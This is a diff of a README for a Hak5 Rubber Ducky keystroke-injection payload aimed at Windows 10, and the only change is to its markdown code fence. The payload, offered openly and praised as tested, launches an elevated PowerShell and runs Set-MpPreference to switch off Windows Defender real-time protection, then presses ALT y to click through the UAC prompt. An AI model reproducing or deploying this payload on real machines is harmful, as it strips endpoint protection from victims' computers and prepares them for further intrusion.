@@ -1,5 +1,5 @@
 There are so many payloads out there that claim they disable Windows Defender but none come anywhere close. I have tested this and I can say with 100% confidence that this works.
-``
+```
 REM AUTHOR: Eddie Devine, Hak5darren
 REM TARGET: Windows 10
 REM DESCRIPTION: Disables Windows Defender.
@@ -12,4 +12,4 @@ STRING powershell start powershell -A 'Set-MpPreference -DisableRea $true' -V ru
 ENTER
 DELAY 1000
 ALT y
-``
+```
